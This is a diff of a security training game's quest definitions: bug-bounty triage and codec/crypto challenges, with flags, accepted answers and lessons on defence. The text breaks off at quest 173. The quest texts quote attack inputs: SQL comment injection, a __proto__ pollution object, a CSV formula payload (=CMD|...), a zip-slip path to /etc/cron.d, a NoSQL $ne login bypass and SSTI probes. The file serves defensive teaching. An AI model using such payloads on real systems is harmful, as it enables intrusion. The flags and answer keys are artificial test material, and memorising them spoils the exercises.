-    'Disable DTD / DOCTYPE declarations and external entity resolution in every XML parser — or migrate data APIs to strict JSON.'),
+  makeQuest(145, 'hard', 'Bounty Triage Ops', 'Bounty #10: Live CVSS v3.1 XXE File-Read Triage',
+    '[BOUNTY LOGIC] Score an unauthenticated XXE local file read using "cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N" and submit the exact numeric Base Score!',
+    ['7.5', '7.5 high'],
+    'Run: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N', 'cvss',
+    'Unauthenticated high-confidentiality file reads score 7.5 High under CVSS v3.1.',
+    { category: 'Web' }),
 
-  makeQuest(146, 'hard', 'Bounty Triage Ops', 'Bounty #11: Second-Order SQL Injection Trace',
-    'Bounty Report #B-11: A signup form safely stores username "admin\'--" via parameterized SQL, but a nightly reporting job concatenates that stored username into raw SQL. What single coding rule stops BOTH first-order and second-order SQLi?',
-    ['parameterized queries', 'prepared statements', 'parameterized', 'bind parameters'],
-    'Use _____________ queries / prepared statements everywhere — even on DB-sourced values.', 'bounties',
-    'Treat data read back from your own database as untrusted; use parameterized queries on every SQL statement without exception.'),
+  makeQuest(146, 'hard', 'Bounty Triage Ops', 'Bounty #11: Live API Admin RBAC Enforcement (BFLA)',
+    '[⚡ LIVE ACTION] Regular users reached DELETE /api/admin/users/42 because admin role middleware was missing! Enforce deny-by-default RBAC LIVE via "patch api rbac-admin"!',
+    ['fs{patch_api_rbac}'],
+    'Execute live command: patch api rbac-admin', 'patch',
+    'Enforce explicit role/capability RBAC middleware on every administrative endpoint (OWASP API5).',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+api\\s+rbac-admin$'], actionExample: 'patch api rbac-admin' }),
 
-  makeQuest(147, 'hard', 'Bounty Triage Ops', 'Bounty #12: Prototype Pollution Hardening (JS/Node)',
-    'Bounty Report #B-12: A recursive JSON merge utility lets attackers inject {"__proto__":{"isAdmin":true}}, polluting Object.prototype across the Node.js process. Which JS method creates a dictionary with NO prototype chain?',
-    ['object.create(null)', 'map', 'new map()'],
-    'JavaScript built-in: Object.create(____) (or Map).', 'bounties',
-    'Reject __proto__, constructor, and prototype keys during recursive merges and store untrusted lookup dictionaries in Map or Object.create(null).'),
+  makeQuest(147, 'hard', 'Bounty Triage Ops', 'Bounty #12: Live CSV Formula Neutralization Patch',
+    '[⚡ LIVE ACTION] Neutralize spreadsheet formula payloads (=CMD|...) in admin CSV exports by prefixing leading =+-@ cells LIVE via "patch csv escape-formula"!',
+    ['fs{patch_csv_escape}'],
+    'Execute live command: patch csv escape-formula', 'patch',
+    'Escaping leading =, +, -, @ characters protects analysts opening exported CSVs in Excel/Calc.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+csv\\s+escape-formula$'], actionExample: 'patch csv escape-formula' }),
 
-  makeQuest(148, 'hard', 'Bounty Triage Ops', 'Bounty #13: SSRF DNS Rebinding Mitigation',
-    'Bounty Report #B-13: An SSRF filter resolves a domain once (public IP passes), then fetch() resolves it a second time 10ms later to 127.0.0.1 (TTL=0). How do you defeat DNS rebinding cleanly?',
-    ['pin ip', 'connect by ip', 'validate resolved ip', 'ip pinning', 'resolve once'],
-    'Resolve DNS once, verify the IP is not private/loopback, and ___/connect directly to that validated IP.', 'bounties',
-    'Pin the verified public IP directly in the outbound socket/dispatcher and block redirects to RFC1918/link-local/loopback CIDR ranges.'),
+  makeQuest(148, 'hard', 'Bounty Triage Ops', 'Bounty #13: Live Zip Slip Realpath Guard',
+    '[⚡ LIVE ACTION] Harden archive extraction so "../../../../etc/cron.d/" traversal is blocked via canonical realpath validation LIVE using "patch upload-zip check-realpath"!',
+    ['fs{patch_zip_realpath}'],
+    'Execute live command: patch upload-zip check-realpath', 'patch',
+    'Verify resolved realpath.startsWith(targetDir + sep) before writing any archive entry.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+upload-zip\\s+check-realpath$'], actionExample: 'patch upload-zip check-realpath' }),
 
-  makeQuest(149, 'elite', 'Bounty Triage Ops', 'Bounty #14: Live CVSS v3.1 Base Score Triage',
-    'Bounty Report #B-14: Use TerminalDeck\'s built-in CVSS calculator ("cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H") for an unauthenticated remote code execution vulnerability. Submit the exact numeric Base Score (e.g. 9.8).',
-    ['9.8', '9.8 critical', 'critical 9.8'],
-    'Run built-in tool: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H', 'cvss',
-    'Accurate CVSS v3.1 scoring aligns bounty payouts, SLA patch deadlines, and executive risk communication cleanly.'),
+  makeQuest(149, 'elite', 'Bounty Triage Ops', 'Bounty #14: Live CVSS v3.1 Critical RCE Scoring',
+    '[BOUNTY LOGIC] Run built-in "cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H" for an unauthenticated RCE and submit the exact numeric Base Score!',
+    ['9.8', '9.8 critical'],
+    'Run: cvss AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H', 'cvss',
+    'Accurate CVSS v3.1 scoring drives critical 24-hour patch SLAs cleanly.',
+    { category: 'Web' }),
 
-  makeQuest(150, 'elite', 'Bounty Triage Ops', 'Bounty #15: Constant-Time HMAC Verification + World Key',
-    `Bounty Report #B-15: Comparing HMAC/API secrets with "===" leaks timing byte-by-byte. Decode the bounty verification artifact "${b64(atbash('FS{CONSTANT_TIME_OK}'))}" (b64dec -> atbash) to confirm constant-time security!`,
+  makeQuest(150, 'elite', 'Bounty Triage Ops', 'Bounty #15: Constant-Time HMAC Artifact Unwrap',
+    `[CRYPTO LAB] Decode the constant-time verification artifact "${b64(atbash('FS{CONSTANT_TIME_OK}'))}" (b64dec -> atbash) offline!`,
     ['fs{constant_time_ok}', 'constant_time_ok'],
-    'Run built-in tools: b64dec <token> -> atbash <output>', 'b64dec',
-    'Always verify HMAC signatures and secret tokens with crypto.timingSafeEqual() to eliminate timing side-channel leaks.'),
+    'Chain: b64dec <token> -> atbash <output>', 'b64dec',
+    'Always compare HMAC tags with crypto.timingSafeEqual() to eliminate timing side-channels.',
+    { category: 'Crypto' }),
 
-  /* ==================== +50 EXPANSION: 35 MORE BUG BOUNTY CHALLENGES (#16-#50) + 15 CRYPTO/CODEC LAB CHALLENGES (151 - 200) ==================== */
-  /* --- 15 NEW EASY CHALLENGES (151 - 165) --- */
-  makeQuest(151, 'easy', 'Bounty Triage Ops', 'Bounty #16: Clickjacking Framing Defense',
-    'Bounty Report #B-16: An attacker embeds a fintech account-deletion page inside an invisible <iframe> to trick users into clicking "Delete Account". Which CSP directive (frame-_________) blocks all cross-origin framing?',
-    ['frame-ancestors', 'frame-ancestors none', 'x-frame-options'],
-    'CSP directive starting with frame-...', 'bounties',
-    'Set Content-Security-Policy: frame-ancestors \'none\' alongside X-Frame-Options: DENY on all sensitive pages.'),
+  makeQuest(151, 'easy', 'Bounty Triage Ops', 'Bounty #16: Live Host Header Poisoning Recon',
+    '[WEB RECON] Probe "curl http://10.10.50.90/forgot-password" to catch Host-header password-reset poisoning and capture its auditFlag!',
+    ['fs{host_hdr_poison_90}'],
+    'Run: curl http://10.10.50.90/forgot-password', 'curl',
+    'Generate reset and OAuth links strictly from a configured base URL constant, never req.headers.host.',
+    { category: 'Web' }),
 
-  makeQuest(152, 'easy', 'Bounty Triage Ops', 'Bounty #17: Exposed .git/HEAD Repository Leak',
-    'Bounty Report #B-17: Visiting https://shop.example/.git/HEAD returns "ref: refs/heads/main", letting anyone dump the full private source code. What web server rule immediately seals this exposure?',
-    ['deny .git', 'block .git', '404', '403', 'remove .git'],
-    'Deny/block public HTTP access to dot-directories (/.git) and never deploy .git folders to webroot.', 'bounties',
-    'Configure Nginx/Apache to deny all hidden dotfiles (/\\.) and deploy clean build artifacts without .git history.'),
+  makeQuest(152, 'easy', 'Bounty Triage Ops', 'Bounty #17: Live Host Header Hardcode Fix',
+    '[⚡ LIVE ACTION] Patch the password-reset link builder to use a configured base URL instead of Host header LIVE via "patch host-header hardcode"!',
+    ['fs{patch_host_hardcode}'],
+    'Execute live command: patch host-header hardcode', 'patch',
+    'Hardcoding/allowlisting the canonical domain neutralizes password-reset link hijacking.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+host-header\\s+hardcode$'], actionExample: 'patch host-header hardcode' }),
 
-  makeQuest(153, 'easy', 'Bounty Triage Ops', 'Bounty #18: Missing Cookie HttpOnly Flag',
-    'Bounty Report #B-18: A session cookie lacks a critical flag, allowing any XSS script to read it via document.cookie. Name this 8-letter cookie security attribute.',
-    ['httponly'],
-    '8-letter cookie flag combining HTTP + Only.', 'bounties',
-    'Mark all authentication cookies HttpOnly; Secure; SameSite=Lax (or Strict) so JavaScript can never exfiltrate them.'),
+  makeQuest(153, 'easy', 'Bounty Triage Ops', 'Bounty #18: Live SVG Inline Upload Recon & Fix',
+    '[⚡ LIVE ACTION] Probe "curl -i http://10.10.50.90/uploads/avatar.svg" — SVG is served inline! Force safe download/rasterization LIVE via "patch svg attachment"!',
+    ['fs{svg_inline_90}', 'fs{patch_svg_attach}'],
+    'Step 1: curl -i http://10.10.50.90/uploads/avatar.svg  |  Step 2: patch svg attachment', 'patch',
+    'SVGs are executable XML — serve them as attachment from a sandbox domain or convert to PNG/WebP.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+svg\\s+attachment$'], actionExample: 'patch svg attachment' }),
 
-  makeQuest(154, 'easy', 'Bounty Triage Ops', 'Bounty #19: CSRF SameSite Cookie Attribute',
-    'Bounty Report #B-19: A cross-site POST form silently triggers an email change because the session cookie is sent on third-party requests. Which 8-letter cookie attribute (Strict/Lax) blocks cross-site CSRF cookies?',
-    ['samesite', 'samesite=strict', 'samesite=lax'],
-    '8-letter attribute: Same____.', 'bounties',
-    'Combine SameSite=Lax/Strict cookies with server-validated synchronizer CSRF tokens for layered anti-CSRF defense.'),
+  makeQuest(154, 'easy', 'Bounty Triage Ops', 'Bounty #19: Live Open Redirect Recon & Fix',
+    '[⚡ LIVE ACTION] Probe "curl -i http://10.10.50.90/logout?next=https://evil.test" — it redirects externally! Restrict redirects to relative paths LIVE via "patch redirect relative"!',
+    ['fs{open_redir_302}', 'fs{patch_redir_rel}'],
+    'Step 1: curl -i http://10.10.50.90/logout?next=https://evil.test  |  Step 2: patch redirect relative', 'patch',
+    'Allowing only relative paths starting with a single "/" eliminates phishing open redirects.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+redirect\\s+relative$'], actionExample: 'patch redirect relative' }),
 
-  makeQuest(155, 'easy', 'Bounty Triage Ops', 'Bounty #20: Sensitive Data in URL Query String',
-    'Bounty Report #B-20: Password reset tokens appear in "/reset?token=secret123", leaking via browser history, server logs, and Referer headers. Which HTTP method & location should carry secrets instead of GET query strings?',
-    ['post body', 'post', 'header', 'authorization header'],
-    'Send tokens inside a ____ body or Authorization header, never in URL query params.', 'bounties',
-    'URL query parameters are logged in proxies, CDNs, and Referer headers; pass credentials exclusively in POST bodies or headers.'),
+  makeQuest(155, 'easy', 'Bounty Triage Ops', 'Bounty #20: Live Verbose Debug Trace Recon & Off',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.50.90/debug/trace" — full stack traces & SQL paths leak on 500! Disable DEBUG mode LIVE via "patch debug off"!',
+    ['fs{debug_stack_500}', 'fs{patch_debug_off}'],
+    'Step 1: curl http://10.10.50.90/debug/trace  |  Step 2: patch debug off', 'patch',
+    'Disable debug mode in production and return sanitized error IDs while logging details server-side.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+debug\\s+off$'], actionExample: 'patch debug off' }),
 
-  makeQuest(156, 'easy', 'Bounty Triage Ops', 'Bounty #21: Open Redirect Phishing Pivot',
-    'Bounty Report #B-21: Visiting "/logout?next=https://evil.tld" redirects victims smoothly from a trusted domain to a credential harvester. What path format should "?next=" restrict redirects to?',
-    ['relative path', 'relative', 'same-origin', 'allowlist'],
-    'Allow only ________ paths starting with a single "/" (rejecting "//evil.tld" and full external URLs).', 'bounties',
-    'Validate redirect destinations against strict relative paths or an explicit domain allowlist to stop open-redirect phishing.'),
+  makeQuest(156, 'easy', 'Bounty Triage Ops', 'Bounty #21: Live Reset Token CSPRNG Upgrade',
+    '[⚡ LIVE ACTION] Replace predictable 4-digit password reset codes with 128-bit CSPRNG tokens LIVE via "patch reset csprng"!',
+    ['fs{patch_reset_csprng}'],
+    'Execute live command: patch reset csprng', 'patch',
+    'Always generate reset tokens with >= 128 bits from crypto.randomBytes and expire in 15 minutes.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+reset\\s+csprng$'], actionExample: 'patch reset csprng' }),
 
-  makeQuest(157, 'easy', 'Bounty Triage Ops', 'Bounty #22: Password Reset Token Entropy',
-    'Bounty Report #B-22: Password reset codes are 4-digit numbers (0000–9999) with no rate limit, crackable in under 2 seconds. Name the cryptographic generator requirement (CS____) needed for unguessable tokens.',
-    ['csprng', 'randombytes', 'cryptographically secure'],
-    '6-letter acronym: Cryptographically Secure Pseudo-Random Number Generator.', 'bounties',
-    'Generate reset tokens with >= 128 bits from a CSPRNG (crypto.randomBytes), expire in 15 minutes, and rate-limit strictly.'),
+  makeQuest(157, 'easy', 'Bounty Triage Ops', 'Bounty #22: Live Generic Login Error Hardening',
+    '[⚡ LIVE ACTION] Stop account enumeration ("User not found" vs "Wrong password") by enforcing uniform generic auth responses LIVE via "patch error generic"!',
+    ['fs{patch_error_generic}'],
+    'Execute live command: patch error generic', 'patch',
+    'Uniform authentication error messages and consistent hashing latency stop automated email harvesting.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+error\\s+generic$'], actionExample: 'patch error generic' }),
 
-  makeQuest(158, 'easy', 'Bounty Triage Ops', 'Bounty #23: Verbose Stack Trace Disclosure',
-    'Bounty Report #B-23: Triggering an invalid ID returns a full Node.js/Python stack trace showing internal file paths, ORM versions, and SQL snippets. What runtime mode must be disabled in production?',
-    ['debug', 'debug mode', 'stack trace'],
-    '5-letter setting: DEBUG=false.', 'bounties',
-    'Disable debug mode in production; log detailed traces server-side while returning generic sanitized error IDs to clients.'),
+  makeQuest(158, 'easy', 'Bounty Triage Ops', 'Bounty #23: Live OTP Brute-Force Rate Limit',
+    '[⚡ LIVE ACTION] Cap 6-digit OTP verification at 5 tries with exponential lockout LIVE via "patch rate-limit otp"!',
+    ['fs{patch_rl_otp}'],
+    'Execute live command: patch rate-limit otp', 'patch',
+    'Enforce strict per-code attempt limits and per-IP throttling on every OTP verification endpoint.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+rate-limit\\s+otp$'], actionExample: 'patch rate-limit otp' }),
 
-  makeQuest(159, 'easy', 'Bounty Triage Ops', 'Bounty #24: Account Enumeration via Login Errors',
-    'Bounty Report #B-24: /login replies "User not found" vs "Wrong password", allowing attackers to harvest valid customer emails. What should the API return for BOTH cases?',
-    ['generic error', 'invalid credentials', 'same message', 'generic message'],
-    'Return one _______ message like "Invalid credentials" with uniform timing.', 'bounties',
-    'Uniform generic authentication errors and consistent hashing latency prevent automated account enumeration.'),
+  makeQuest(159, 'easy', 'Bounty Triage Ops', 'Bounty #24: Live Negative Cart Quantity Fix',
+    '[⚡ LIVE ACTION] Fix negative-quantity business logic manipulation (qty:-5) by enforcing positive integer schema bounds LIVE via "patch cart positive-qty"!',
+    ['fs{patch_cart_qty}'],
+    'Execute live command: patch cart positive-qty', 'patch',
+    'Always validate positive integer bounds and compute prices authoritatively server-side.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cart\\s+positive-qty$'], actionExample: 'patch cart positive-qty' }),
 
-  makeQuest(160, 'easy', 'Bounty Triage Ops', 'Bounty #25: Missing Rate Limit on OTP Verification',
-    'Bounty Report #B-25: A 6-digit login OTP allows unlimited guesses without lockout. What defensive control limits failed attempts per IP and account to stop brute-force guessing?',
-    ['rate limiting', 'rate limit', 'lockout', 'throttling'],
-    'Two words: ____ Limiting (plus exponential backoff / attempt cap).', 'bounties',
-    'Cap OTP verification at 3–5 attempts per issued code, expire within 5 minutes, and apply per-account + per-IP rate limiting.'),
+  makeQuest(160, 'easy', 'Bounty Triage Ops', 'Bounty #25: Live NoSQL Operator Probe & Fix',
+    '[⚡ LIVE ACTION] Probe "curl http://10.10.50.90/api/mongo-login" (and grep waf.log for 942490) — {"$ne":""} bypassed login! Enforce strict string type validation LIVE via "patch nosql validate-string"!',
+    ['fs{nosql_ne_bypass}', 'fs{nosql_op_942}', 'fs{patch_nosql_str}'],
+    'Step 1: curl http://10.10.50.90/api/mongo-login  |  Step 2: patch nosql validate-string', 'patch',
+    'Validate primitive scalar types (string/number) via strict schemas before passing input to NoSQL queries.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nosql\\s+validate-string$'], actionExample: 'patch nosql validate-string' }),
 
   makeQuest(161, 'easy', 'Codec & Crypto Lab', 'Base32 TOTP Seed Artifact Decode',
-    `Codec Lab -> An audit recovered a Base32-encoded defensive tag: "${b32('FS{BASE32_READY}')}". Use TerminalDeck's built-in "b32dec" tool to decode it!`,
+    `[CRYPTO LAB] Audit recovered a Base32 defensive tag: "${b32('FS{BASE32_READY}')}". Decode it offline with "b32dec"!`,
     ['fs{base32_ready}', 'base32_ready'],
-    'Run built-in decoder: b32dec <string>', 'b32dec',
-    'RFC 4648 Base32 is widely used for TOTP authenticator seeds, Tor onion addresses, and case-insensitive forensic tags.'),
+    'Run: b32dec <string>', 'b32dec',
+    'RFC 4648 Base32 is used for TOTP authenticator seeds, onion addresses, and forensic tokens.',
+    { category: 'Crypto' }),
 
   makeQuest(162, 'easy', 'Codec & Crypto Lab', 'ROT47 Obfuscated Config Recovery',
-    `Codec Lab -> A suspicious script obfuscated a service tag using ROT47: "${rot47('FS{ROT47_CLEAR}')}". Use TerminalDeck's built-in "rot47" tool to decode it!`,
+    `[CRYPTO LAB] Script obfuscated a service tag using ROT47: "${rot47('FS{ROT47_CLEAR}')}". Decode offline via "rot47"!`,
     ['fs{rot47_clear}', 'rot47_clear'],
-    'Run built-in decoder: rot47 <string>', 'rot47',
-    'ROT47 rotates all printable ASCII characters (33-126) by 47 positions and is its own inverse — decode cleanly offline in TTY0!'),
+    'Run: rot47 <string>', 'rot47',
+    'ROT47 rotates all printable ASCII characters (33-126) by 47 positions and is its own inverse.',
+    { category: 'Crypto' }),
 
   makeQuest(163, 'easy', 'Codec & Crypto Lab', 'Morse Code Covert Beacon Decode',
-    `Codec Lab -> Radio/DNS timing telemetry decoded to Morse: "${toMorse('SHIELD UP')}". Use TerminalDeck's built-in "morse-dec" tool to recover the message!`,
-    ['shield up', 'shieldup'],
-    'Run built-in decoder: morse-dec <morse>', 'morse-dec',
-    'Built-in offline decoders eliminate the risk of pasting sensitive CTF or incident artifacts into untrusted web tools.'),
+    `[CRYPTO LAB] Timing telemetry decoded to Morse: "${toMorse('SHIELD UP 163')}". Decode via "morse-dec"!`,
+    ['shield up 163', 'shieldup163'],
+    'Run: morse-dec <morse>', 'morse-dec',
+    'Offline decoders keep sensitive CTF and incident artifacts inside your machine.',
+    { category: 'Crypto' }),
 
-  makeQuest(164, 'easy', 'Codec & Crypto Lab', 'HTML Entity Escaped Payload Inspection',
-    'Codec Lab -> Inspect an HTML-entity-encoded tag captured in WAF logs: "&#70;&#83;&#123;&#88;&#83;&#83;&#95;&#79;&#75;&#125;". Run built-in "htmldec" to decode it safely!',
+  makeQuest(164, 'easy', 'Codec & Crypto Lab', 'WAF HTML-Entity Payload Decode',
+    '[WEB/CRYPTO LAB] Inspect "/var/log/waf.log" line 1 ("grep 941100 /var/log/waf.log") and decode the decimal HTML entities using "htmldec"!',
     ['fs{xss_ok}', 'xss_ok'],
-    'Run built-in decoder: htmldec <entities>', 'htmldec',
-    'Attackers mix decimal/hex HTML entities to slip past naive regex WAF filters; decode entities before signature analysis.'),
+    'Chain: grep 941100 /var/log/waf.log -> htmldec <entities>', 'htmldec',
+    'Decode decimal/hex HTML entities before matching payloads against WAF rules.',
+    { category: 'Crypto' }),
 
-  makeQuest(165, 'easy', 'Codec & Crypto Lab', 'Magic Auto-Decoder Reconnaissance',
-    `Codec Lab -> Unknown encoded blob intercepted: "${b64(hex('FS{MAGIC_CODEC}'))}". Test TerminalDeck's smart "autodecode" (or chain b64dec -> hex2txt) to unwrap it automatically!`,
+  makeQuest(165, 'easy', 'Codec & Crypto Lab', 'Smart Multi-Layer Auto-Decode Lab',
+    `[CRYPTO LAB] Unknown encoded blob intercepted: "${b64(hex('FS{MAGIC_CODEC}'))}". Run "autodecode <blob>" (or b64dec -> hex2txt) to unwrap it!`,
     ['fs{magic_codec}', 'magic_codec'],
-    'Run: autodecode <blob> (or b64dec -> hex2txt)', 'autodecode',
-    'Automated recursive decoding accelerates SOC alert triage when malware stacks multiple encodings together.'),
+    'Run: autodecode <blob>', 'autodecode',
+    'Recursive multi-layer auto-decoding speeds up SOC triage on stacked malware strings.',
+    { category: 'Crypto' }),
 
-  /* --- 15 NEW NORMAL CHALLENGES (166 - 180) --- */
-  makeQuest(166, 'normal', 'Bounty Triage Ops', 'Bounty #26: Business Logic Negative Quantity Cart Bug',
-    'Bounty Report #B-26: Submitting {"item":"laptop","qty":-5} to /api/cart credits $5,000 to the buyer\'s wallet. What server-side input rule fixes negative-quantity price manipulation?',
-    ['positive integer', 'validate quantity', 'qty > 0', 'schema validation', 'unsigned integer'],
-    'Enforce strict server-side ________ integer validation (qty >= 1) and recalculate totals strictly on the server.', 'bounties',
-    'Never trust client-computed prices or unvalidated numeric signs; enforce positive integer bounds and authoritative server pricing.'),
+  /* --- NORMAL BOUNTY & CRYPTO OPS (166 - 180) --- */
+  makeQuest(166, 'normal', 'Bounty Triage Ops', 'Bounty #26: Live Headless PDF Sandbox Isolation',
+    '[⚡ LIVE ACTION] An HTML-to-PDF renderer read file:///etc/passwd via iframe! Isolate PDF rendering in an egress-blocked sandbox LIVE via "patch pdf sandbox"!',
+    ['fs{patch_pdf_sandbox}'],
+    'Execute live command: patch pdf sandbox', 'patch',
+    'Run HTML-to-PDF renderers in ephemeral egress-blocked containers with zero local file:// access.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+pdf\\s+sandbox$'], actionExample: 'patch pdf sandbox' }),
 
-  makeQuest(167, 'normal', 'Bounty Triage Ops', 'Bounty #27: Host Header Password Reset Poisoning',
-    'Bounty Report #B-27: Sending "Host: attacker.tld" on /forgot-password causes the server to email a reset link pointing to https://attacker.tld/reset?tok=.... How do you stop Host Header injection?',
-    ['hardcode domain', 'allowlist host', 'configured base url', 'server_name', 'base url'],
-    'Generate email links from a hardcoded/configured ____ URL instead of req.headers.host.', 'bounties',
-    'Always build password-reset and OAuth callback links from an explicit server config constant, never from client Host headers.'),
+  makeQuest(167, 'normal', 'Bounty Triage Ops', 'Bounty #27: Live OAuth PKCE S256 Enforcement',
+    '[⚡ LIVE ACTION] Protect mobile/SPA OAuth authorization codes from local URI hijacking LIVE via "patch oauth pkce=s256"!',
+    ['fs{patch_oauth_pkce}'],
+    'Execute live command: patch oauth pkce=s256', 'patch',
+    'OAuth 2.1 requires PKCE (S256) on all public clients to stop authorization-code interception.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+oauth\\s+pkce(=s256)?$'], actionExample: 'patch oauth pkce=s256' }),
 
-  makeQuest(168, 'normal', 'Bounty Triage Ops', 'Bounty #28: Stored XSS via SVG File Upload',
-    'Bounty Report #B-28: Users can upload ".svg" avatars served inline with Content-Type: image/svg+xml, allowing embedded <script> execution on your main domain. Which Content-Disposition value forces download instead of inline execution?',
-    ['attachment', 'content-disposition: attachment'],
-    '10-letter value: Content-Disposition: __________, or convert uploads to raster WebP/PNG on a separate sandbox domain.', 'bounties',
-    'SVGs are executable XML documents — rasterize user avatars to PNG/WebP or serve uploads from an isolated sandbox domain with attachment headers.'),
+  makeQuest(168, 'normal', 'Bounty Triage Ops', 'Bounty #28: Live SSTI Template Context Fix',
+    '[⚡ LIVE ACTION] Inspect "grep 949110 /var/log/waf.log" — Jinja2 evaluated {{7*7}}! Bind user strings strictly as escaped context variables LIVE via "patch template context-var"!',
+    ['fs{ssti_jinja_49}', 'fs{patch_ssti_ctx}'],
+    'Step 1: grep 949110 /var/log/waf.log  |  Step 2: patch template context-var', 'patch',
+    'Never pass untrusted strings as template source code — pass them exclusively as context data variables.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+template\\s+context-var$'], actionExample: 'patch template context-var' }),
 
-  makeQuest(169, 'normal', 'Bounty Triage Ops', 'Bounty #29: JWT Weak Secret Brute-Force Audit',
-    'Bounty Report #B-29: An HS256 JWT is signed with the dictionary word "secret123", allowing offline forging of admin tokens via hashcat. What minimum bit length should an HS256 signing key have (or switch to RS256/EdDSA)?',
-    ['256', '256 bits', '32 bytes'],
-    'Matches the SHA-___ output size in bits.', 'bounties',
-    'Use at least 256 bits (32 random CSPRNG bytes) for HS256 keys — or asymmetric RS256/EdDSA with rotating JWKS keys.'),
+  makeQuest(169, 'normal', 'Bounty Triage Ops', 'Bounty #29: Live __Host- Cookie Tossing Lock',
+    '[⚡ LIVE ACTION] Stop compromised subdomains from overwriting main session cookies by enforcing the host-only __Host- prefix LIVE via "patch cookie __host-"!',
+    ['fs{patch_cookie_host}'],
+    'Execute live command: patch cookie __host-', 'patch',
+    'Prefixing critical cookies with __Host- forces browsers to enforce Secure, Path=/, and strict host-only scoping.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cookie\\s+__host-?$'], actionExample: 'patch cookie __host-' }),
 
-  makeQuest(170, 'normal', 'Bounty Triage Ops', 'Bounty #30: API Excessive Data Exposure (OWASP API3)',
-    'Bounty Report #B-30: GET /api/public/comments returns full user objects including passwordHash, homeAddress, and mfaSecret, which the frontend merely hides in CSS. What defensive practice prevents this leak?',
-    ['dto', 'field allowlist', 'serialization filter', 'projection', 'select specific fields'],
-    'Return explicit allowlisted ___ / response projections instead of raw ORM database entities.', 'bounties',
-    'Never serialize raw database models straight to JSON; project only explicitly safe public fields in every API response.'),
+  makeQuest(170, 'normal', 'Bounty Triage Ops', 'Bounty #30: Live WebSocket Origin Allowlist (CSWSH)',
+    '[⚡ LIVE ACTION] Prevent Cross-Site WebSocket Hijacking on wss:// upgrades by strictly validating the Origin header LIVE via "patch ws check-origin"!',
+    ['fs{patch_ws_origin}'],
+    'Execute live command: patch ws check-origin', 'patch',
+    'Validate WebSocket handshake Origin headers AND require short-lived anti-CSRF tickets or Bearer tokens.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+ws\\s+check-origin$'], actionExample: 'patch ws check-origin' }),
 
-  makeQuest(171, 'normal', 'Bounty Triage Ops', 'Bounty #31: Broken Function Level Authorization (BFLA)',
-    'Bounty Report #B-31: A regular user discovers that sending DELETE /api/admin/users/42 works because the route only checked isAuthenticated() instead of checking admin role. Name this 4-letter OWASP API5 acronym.',
-    ['bfla', 'broken function level authorization'],
-    'Broken Function Level Authorization (4 letters).', 'bounties',
-    'Enforce explicit role/capability RBAC middleware on every administrative route, defaulting to deny-by-default.'),
+  makeQuest(171, 'normal', 'Bounty Triage Ops', 'Bounty #31: Live ReDoS Event-Loop Protection',
+    '[⚡ LIVE ACTION] Inspect "grep 920230 /var/log/waf.log" — catastrophic regex backtracking froze Node for 9.8s! Switch to linear-time RE2/bounded regex LIVE via "patch regex re2-limit"!',
+    ['fs{redos_backtrack_9840}', 'fs{patch_regex_re2}'],
+    'Step 1: grep 920230 /var/log/waf.log  |  Step 2: patch regex re2-limit', 'patch',
+    'Avoid nested quantifiers like (a+)+, cap input length, and use linear-time RE2 regex engines.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+regex\\s+re2-limit$'], actionExample: 'patch regex re2-limit' }),
 
-  makeQuest(172, 'normal', 'Bounty Triage Ops', 'Bounty #32: CSV Formula Injection in Admin Exports',
-    'Bounty Report #B-32: A user sets their profile bio to "=CMD|\' /C calc\'!A0", which executes when staff open the exported CSV report in Excel. How do you neutralize CSV formula cells safely?',
-    ['prefix single quote', 'escape leading characters', 'sanitize =', 'quote prefix', 'single quote'],
-    'Prefix any cell starting with =, +, -, or @ with a ______ quote (\') or tab character.', 'bounties',
-    'Neutralize leading =, +, -, @ characters in exported spreadsheets to stop client-side DDE/formula execution on analyst machines.'),
+  makeQuest(172, 'normal', 'Bounty Triage Ops', 'Bounty #32: Live Insecure Deserialization Removal',
+    '[⚡ LIVE ACTION] Replace unsafe Python pickle.loads() session cookies with signed data-only JSON LIVE via "patch session use-json"!',
+    ['fs{patch_session_json}'],
+    'Execute live command: patch session use-json', 'patch',
+    'Never deserialize untrusted pickle/yaml.load/ObjectInputStream payloads — use strict signed JSON.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+session\\s+use-json$'], actionExample: 'patch session use-json' }),
 
-  makeQuest(173, 'normal', 'Bounty Triage Ops', 'Bounty #33: Path Traversal Zip Slip Extraction',
-    'Bounty Report #B-33: Uploading a ZIP containing "../../../../etc/cron.d/evil" overwrites system files during extraction. Name this famous 2-word archive extraction vulnerability (___ Slip).',
-    ['zip slip', 'path traversal'],
-    'Two words: ___ Slip.', 'bounties',
-    'Before writing any extracted archive entry, resolve its canonical realpath and verify path.startsWith(targetDir + path.sep).'),
+  makeQuest(173, 'normal', 'Bounty Triage Ops', 'Bounty #33: Live GraphQL Batching & Complexity Cap',
